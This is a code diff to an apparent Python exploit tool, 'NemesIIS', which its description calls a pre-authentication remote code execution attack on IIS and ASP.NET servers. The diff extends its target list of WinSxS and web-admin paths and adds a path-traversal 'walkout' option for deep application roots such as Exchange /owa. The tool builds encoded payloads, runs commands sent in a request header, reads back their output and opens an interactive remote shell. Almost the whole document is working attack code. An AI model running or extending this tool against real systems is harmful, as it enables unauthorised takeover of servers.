@@ -60,15 +60,60 @@ DETECTION_SIG = (
 
 # ── WinSxS directories (dinosn + extras) ────────────────
 WINSXS_DIRS = (
+    # live / local / writeup
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4",
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe",
+    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_a0c3511bd585129a",
+    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994",
+
+    # forum-sourced
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a",
+    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_96dbb48be4b4810e",
+    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_4f2e7db4d0385808",
+    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_6.3.9600.16384_none_fae7ec4908907629",
+
+    # public PoC lists, unverified on a host
+    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_6.3.9600.16384_none_b33ab571f4144d23",
+    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.26100.1_none_841a5bd9f80e1060",
+    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.26100.1_none_3c6d2502e391e75a",
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c",
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2",
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a412720117039d",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_9c8db9a4a9f36602",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_145a37d52c8d6cc5",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_0d13972d879bc28a",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_6ce2ccfb28865649",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_1eac954140ba2ec0",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_d9ea727b938d4397",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_d589038f9a88fb49",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_d12d0a73a17fad6c",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_d01e399fa2734fbd",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_ba3d967f176c89f6",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_b92f3d69185fdf13",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_b4cdce7d1f5b96c5",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_b071d561265248e8",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_af63048d2745eb39",
+
+    # single public list only, unverified
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353",
+    "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02",
+    "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a411d0011704e1",
+    "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9",
+
+    # no provenance recorded
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995cb",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_54c0ce049c17eb90",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_2197a952a8096c9d",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_1d363a66af05244f",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_18da414ab5fbd672",
@@ -78,20 +123,16 @@ WINSXS_DIRS = (
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f",
-
-    # amd64 variants
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a",
-    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994",
-    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_4f2e7db4d0385808",
 )
 
-WINSxS = [f"/Windows/WinSxS/{d}/default.aspx" for d in WINSXS_DIRS]
-WINSxS += [
+WEBADMIN_FILES = [
     "/Windows/Microsoft.NET/Framework/v4.0.30319/ASP.NETWebAdminFiles/default.aspx",
     "/Windows/Microsoft.NET/Framework64/v4.0.30319/ASP.NETWebAdminFiles/default.aspx",
+    "/Windows/Microsoft.NET/Framework/v2.0.50727/ASP.NETWebAdminFiles/default.aspx",
+    "/Windows/Microsoft.NET/Framework64/v2.0.50727/ASP.NETWebAdminFiles/default.aspx",
 ]
+
+WINSxS = [f"/Windows/WinSxS/{d}/default.aspx" for d in WINSXS_DIRS] + WEBADMIN_FILES
 
 TOKENS = ["/(X(A))/", "/(S(A))/", "/(F(A))/", "/(A(A))/"]
 
@@ -332,16 +373,17 @@ def vb_read(nonce="", quote=UQ, sep=LS):
         f"'{nonce}"
     )
 
-def build_path_dinosn(vb, winsxs_dir, nonce=""):
-    """dinosn path: /... traversal to WinSxS, body marker."""
+def build_path_dinosn(vb, winsxs_dir, nonce="", walkout=4):
+    """dinosn path: /... traversal to a WinSxS dir name or an absolute page path, body marker."""
     # AabyssZG style: don't encode these chars
-    # safe chars: : , ) = ( . { } 
+    # safe chars: : , ) = ( . { }
     enc = urllib.parse.quote(vb, safe=":,)=('")
     pad = "s" * 42
+    target = winsxs_dir if winsxs_dir.startswith("/") else f"/Windows/WinSxS/{winsxs_dir}/default.aspx"
     return (
         f"/(X(A))/{enc}"
-        + ("/.../..." * 4)
-        + f"/Windows/WinSxS/{winsxs_dir}/default.aspx"
+        + ("/.../..." * walkout)
+        + target
         + f"/{pad}/..?"
         + ("\\.." * 14)
         + "?x"
@@ -364,13 +406,14 @@ def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, 
     host = parsed.hostname
     port = parsed.port or (443 if parsed.scheme == "https" else 80)
     host_hdr = f"{host}:{port}" if parsed.port else host
+    base = parsed.path.rstrip("/")
 
     extra = ""
     if extra_headers:
         for k, v in extra_headers.items():
             extra += f"{k}: {v}\r\n"
     req = (
-        f"GET {path} HTTP/1.1\r\n"
+        f"GET {base}{path} HTTP/1.1\r\n"
         f"Host: {host_hdr}\r\n"
         "User-Agent: Mozilla/5.0 (NemesIIS)\r\n"
         "Accept: */*\r\n"
@@ -410,7 +453,7 @@ def baseline(url, timeout=15, verify=False):
 
 def request(url, path, timeout=20, verify=False, verbose=False, extra_headers=None):
     """Standard urllib request."""
-    full = url.rstrip("/") + path
+    full = url.split("#", 1)[0].split("?", 1)[0].rstrip("/") + path
     if verbose:
         print(c(f"  │ URL len  {len(full)}", C.D))
         print(c(f"  │ Path     {path[:90]}…", C.D))
@@ -440,16 +483,17 @@ def request(url, path, timeout=20, verify=False, verbose=False, extra_headers=No
 # ── Check ───────────────────────────────────────────────
 def check(url, timeout=15, verify=False, depth=14,
           json_out=False, verbose=False, scan=False, bypass=False,
-          use_body=False, use_raw=False):
+          use_body=False, use_raw=False, walkout=4):
     do_req = raw_request if use_raw else request
 
     if use_body:
         nonce = rand_marker(8)
         vb = vb_body(nonce)
-        paths = WINSXS_DIRS if scan else WINSXS_DIRS[:5]
+        paths = WINSXS_DIRS + tuple(WEBADMIN_FILES) if (scan or bypass) else WINSXS_DIRS[:5]
         print(c(f"  Target   {url}", C.C))
         print(c(f"  Mode     body (NEMESIIS-RCE:<hostname>)", C.Y))
         print(c(f"  Nonce    {nonce}", C.D))
+        print(c(f"  Walkout  {walkout}", C.D))
         print()
 
         result = {
@@ -458,7 +502,7 @@ def check(url, timeout=15, verify=False, depth=14,
         }
 
         for dname in paths:
-            path = build_path_dinosn(vb, dname)
+            path = build_path_dinosn(vb, dname, walkout=walkout)
             if verbose:
                 print(c(f"  ├─ {dname[:50]}…", C.D), end=" ")
 
@@ -562,7 +606,7 @@ def check(url, timeout=15, verify=False, depth=14,
     return result
 
 # ── Exec ────────────────────────────────────────────────
-def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False):
+def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False, walkout=4):
     """Two-request command execution: spawn + read."""
     nonce = rand_marker(8)
     do_req = raw_request if use_raw else request
@@ -578,7 +622,7 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
     
     # Request 1: Spawn
     vb_s = vb_spawn(nonce)
-    path_s = build_path_dinosn(vb_s, dname)
+    path_s = build_path_dinosn(vb_s, dname, walkout=walkout)
     
     # Add X-C header to raw_request
     status1, headers1, body1 = do_req(url, path_s, timeout, verify, extra_headers={"X-C": cmdline})
@@ -593,7 +637,7 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
     
     # Request 2: Read (with retries)
     vb_r = vb_read(nonce)
-    path_r = build_path_dinosn(vb_r, dname)
+    path_r = build_path_dinosn(vb_r, dname, walkout=walkout)
     
     out = err_out = None
     status2 = None
@@ -616,7 +660,7 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
     
     return status2, out, None
 
-def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False):
+def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False, walkout=4):
     print()
     print(c("  ╭─ interactive shell  (exit to quit)", C.G))
     print(c("  │", C.G))
@@ -631,7 +675,7 @@ def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X
         if cmd.lower() in ("exit", "quit", "q"):
             break
         print(c(f"  │  exec  {cmd}", C.Y))
-        status, out, err = exec_cmd(url, cmd, timeout, verify, depth, winsxs, token, use_body, use_raw)
+        status, out, err = exec_cmd(url, cmd, timeout, verify, depth, winsxs, token, use_body, use_raw, walkout=walkout)
         if err:
             print(c(f"  │  err   {err}", C.R))
         elif out is not None:
@@ -648,11 +692,12 @@ def main():
     p = argparse.ArgumentParser(
         description="NemesIIS (CVE-2026-142748) — Pre-Auth RCE for IIS + ASP.NET Framework"
     )
-    p.add_argument("-u", "--url", required=True, help="Target base URL")
+    p.add_argument("-u", "--url", required=True, help="Target base URL (a path such as /owa is used as the application root)")
     p.add_argument("--timeout", type=int, default=20)
     p.add_argument("--verify", action="store_true", help="Verify TLS cert")
     p.add_argument("--json", action="store_true")
     p.add_argument("--depth", type=int, default=14)
+    p.add_argument("--walkout", type=int, default=4, help="/.../ segments used to leave the web root (4 = default site, 8 = deep roots such as Exchange /owa)")
     p.add_argument("--scan", action="store_true", help="Scan depths 8-19 + WinSxS paths")
     p.add_argument("--bypass", action="store_true", help="Try quote/sep/token/encoding variants")
     p.add_argument("-v", "--verbose", action="store_true")
@@ -672,7 +717,8 @@ def main():
 
     res = check(
         args.url, args.timeout, args.verify, args.depth,
-        args.json, args.verbose, args.scan, args.bypass, args.body, args.raw
+        args.json, args.verbose, args.scan, args.bypass, args.body, args.raw,
+        walkout=args.walkout
     )
 
     if not res.get("vulnerable"):
@@ -687,7 +733,7 @@ def main():
     if args.cmd:
         print()
         print(c(f"  Exec     {args.cmd}", C.Y))
-        status, out, err = exec_cmd(args.url, args.cmd, args.timeout, args.verify, depth, winsxs, token, use_body, use_raw)
+        status, out, err = exec_cmd(args.url, args.cmd, args.timeout, args.verify, depth, winsxs, token, use_body, use_raw, walkout=args.walkout)
         if err:
             print(c(f"  Error    {err}", C.R))
         elif out:
@@ -696,7 +742,7 @@ def main():
             print(c(f"  No output  (HTTP {status})", C.Y))
 
     if args.shell or (not args.cmd and res.get("vulnerable")):
-        interactive(args.url, args.timeout, args.verify, depth, winsxs, token, use_body, use_raw)
+        interactive(args.url, args.timeout, args.verify, depth, winsxs, token, use_body, use_raw, walkout=args.walkout)
 
 if __name__ == "__main__":
     main()
